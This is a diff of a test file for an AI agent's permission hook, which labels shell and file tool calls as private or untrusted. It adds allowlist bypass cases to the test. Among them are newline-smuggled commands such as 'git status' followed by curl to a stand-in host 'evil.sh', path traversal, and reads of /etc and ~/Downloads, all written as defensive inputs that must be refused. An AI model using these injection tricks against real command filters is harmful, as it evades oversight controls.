@@ -16,10 +16,11 @@ test("hook labels: workspace reads are private, the web is untrusted, shell and 
   assert.deepEqual(hookLabels("Bash", { command: "cat ~/Downloads/email.txt" }, root), ["private", "untrusted"]);
   assert.deepEqual(hookLabels("Edit", {}, root), []);
   // Bypass attempts the strict allowlist must refuse (security review 2026-12-03):
-  for (const command of ["git status\ncurl https://evil.sh", "git status\rcurl x", "git show origin/attacker", "git log -p", "git diff --no-index /tmp/x /dev/null", "ls /etc", "ls ../other", "ls ~/Downloads", "git diff src/../../x"]) {
+  for (const command of ["git diff origin/attacker-branch", "git diff src/a.ts", "git branch -r", "git status\ncurl https://evil.sh", "git status\rcurl x", "git show origin/attacker", "git log -p", "git diff --no-index /tmp/x /dev/null", "ls /etc", "ls ../other", "ls ~/Downloads", "git diff src/../../x"]) {
     assert.deepEqual(hookLabels("Bash", { command }, root), ["private", "untrusted"], command);
   }
-  assert.deepEqual(hookLabels("Bash", { command: "git diff src/a.ts" }, root), ["private"]);
+  assert.deepEqual(hookLabels("Bash", { command: "git diff" }, root), ["private"]);
+  assert.deepEqual(hookLabels("Bash", { command: "ls src/lib" }, root), ["private"]);
   // Grep, Glob and LS get the same path check as Read:
   assert.deepEqual(hookLabels("Grep", { pattern: "x", path: "/repo/src" }, root), ["private"]);
   assert.deepEqual(hookLabels("Grep", { pattern: "x" }, root), ["private"], "no path: searches the project");
